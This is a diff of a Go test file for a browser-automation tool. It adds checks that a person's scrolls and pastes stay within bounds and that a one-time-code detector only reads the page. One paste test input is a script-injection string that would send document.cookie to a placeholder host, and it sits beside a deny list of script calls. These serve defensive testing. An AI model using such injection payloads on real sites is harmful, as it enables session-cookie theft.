@@ -372,10 +372,12 @@ func TestInv_ActSessionsEndWithClose(t *testing.T) {
 
 // TestInv_ActBrowserOutlastsTheStep: an act session's browser outlasts an
 // act step waiting on every send it may (pirn: a 10-minute budget, up to
-// 5 sends each waiting up to 30 minutes, and 5 minutes' grace), and a
-// running session is never swept. (Review 41.)
+// 5 sends each waiting up to 30 minutes, and 5 minutes' grace), on every
+// hand-over it may ask for (3, review 52) and on every time the person may
+// take the wheel themselves (3, roadmap 12.3), and a running session is
+// never swept. (Review 41.)
 func TestInv_ActBrowserOutlastsTheStep(t *testing.T) {
-	if step := 10*time.Minute + (5+3)*30*time.Minute + 5*time.Minute; reed.SessionTimeout <= step || reed.StaleActAfter <= reed.SessionTimeout {
+	if step := 10*time.Minute + (5+3+3)*30*time.Minute + 5*time.Minute; reed.SessionTimeout <= step || reed.StaleActAfter <= reed.SessionTimeout {
 		t.Errorf("SessionTimeout %v, StaleActAfter %v, a step up to %v", reed.SessionTimeout, reed.StaleActAfter, step)
 	}
 }
@@ -445,6 +447,78 @@ func TestInv_PersonInputIsOnlyKeysAndClicks(t *testing.T) {
 	}
 	if !strings.Contains(reed.HoldJS, "hold.person") || !strings.Contains(reed.ShotJSFor(0), `input[type="password" i], [data-heedle-typed]`) {
 		t.Error("the hold or the mask doesn't know the person")
+	}
+}
+
+// TestInv_PersonScrollsAndPastes: a person's turn of the mouse wheel is
+// two whole numbers at a point on the page, within MaxScroll; what they
+// paste is 1 to MaxPaste bytes of printable text or new lines, reaching
+// the page's script only as a string literal, inserted as an input event
+// with no key pressed, into a field that takes text and is marked first,
+// as a key that edits marks it. Neither opens the hold: what a page sends
+// when scrolled or pasted into is held. Anything else is refused.
+// (Roadmap 12.3.)
+func TestInv_PersonScrollsAndPastes(t *testing.T) {
+	js, err := reed.ScrollJS(10, 20, -30, 400)
+	if err != nil || !strings.Contains(js, "page.mouse.move(10, 20); await page.mouse.wheel(-30, 400)") || !strings.Contains(js, "__heedleHold") {
+		t.Errorf("%s %v", js, err)
+	}
+	for _, s := range [][4]int{{-1, 0, 0, 10}, {0, -1, 0, 10}, {reed.Width, 0, 0, 10}, {0, reed.Height, 0, 10}, {1, 1, 0, 0}, {1, 1, reed.MaxScroll + 1, 0}, {1, 1, 0, -reed.MaxScroll - 1}} {
+		if _, err := reed.ScrollJS(s[0], s[1], s[2], s[3]); !errors.Is(err, reed.ErrInvalid) {
+			t.Errorf("a scroll of %v accepted", s)
+		}
+	}
+	for _, text := range []string{"a", "s3cret", "two\nlines", "é ü", "12\u00a0Rua Augusta", `");fetch("https://x.example/"+document.cookie);("`, "${x}`", strings.Repeat("a", reed.MaxPaste)} {
+		js, err := reed.PasteJS(text)
+		lit, _ := json.Marshal(text)
+		if err != nil || !reed.IsPaste(text) {
+			t.Fatalf("%q refused: %v", text, err)
+		}
+		// The text is there once, as a JSON string literal, the one
+		// argument of insertText.
+		if strings.Count(js, "page.keyboard.insertText(") != 1 || !strings.Contains(js, "page.keyboard.insertText("+strings.ReplaceAll(strings.ReplaceAll(strings.ReplaceAll(string(lit), `\u003c`, "<"), `\u003e`, ">"), `\u0026`, "&")+");") {
+			t.Errorf("%q isn't a literal: %.300s", text, js)
+		}
+		if !strings.Contains(js, "before = await field(true)") || !strings.Contains(js, "if (!before || !before.text) throw") || strings.Index(js, "field(true)") > strings.Index(js, "insertText(") {
+			t.Errorf("the field isn't marked before the paste: %.300s", js)
+		}
+	}
+	for _, text := range []string{"", strings.Repeat("a", reed.MaxPaste+1), "a\tb", "a\rb", "\x00", "a\x1bb", "\xff", "a\u2028b"} {
+		if _, err := reed.PasteJS(text); !errors.Is(err, reed.ErrInvalid) || reed.IsPaste(text) {
+			t.Errorf("%q accepted", text)
+		}
+	}
+	// Neither opens the way, presses a key or clicks.
+	paste, _ := reed.PasteJS("x")
+	scroll, _ := reed.ScrollJS(1, 1, 0, 10)
+	for _, js := range []string{paste, scroll} {
+		for _, bad := range []string{"h.person = Date.now()", ".press(", ".click(", "keyboard.type(", "h.open"} {
+			if strings.Contains(js, bad) {
+				t.Errorf("%q in %.200s", bad, js)
+			}
+		}
+	}
+}
+
+// TestInv_CodeFieldIsReadOutsideThePage: the script that says whether a
+// page shows a field for a one-time code reads every frame in an isolated
+// world (worldsJS's inWorlds), as masking does, and never runs anything in
+// the page's own script; it changes nothing in the page or the hold, and
+// answers only yes or no, so all it can do is have a step pause (roadmap
+// 12.3).
+func TestInv_CodeFieldIsReadOutsideThePage(t *testing.T) {
+	js := reed.CodeFieldJS
+	if !strings.Contains(js, "inWorlds(page, probe, null, false)") || !strings.Contains(js, "Page.createIsolatedWorld") || !strings.Contains(js, `one-time-code`) {
+		t.Fatalf("not read in an isolated world of every frame: %s", js)
+	}
+	rule := js[strings.Index(js, "const probe = (() => {"):]
+	for _, bad := range []string{"page.evaluate", ".evaluate(", "addInitScript", "exposeFunction", "__heedleHold", "setAttribute", ".click(", "keyboard", "mouse", ".fill(", "route(", "fetch("} {
+		if strings.Contains(rule, bad) {
+			t.Errorf("the rule's script has %q: it may only read", bad)
+		}
+	}
+	if !strings.HasSuffix(strings.TrimSpace(rule), `? "yes" : "no"; }`) {
+		t.Errorf("it answers more than yes or no: %s", rule)
 	}
 }
 
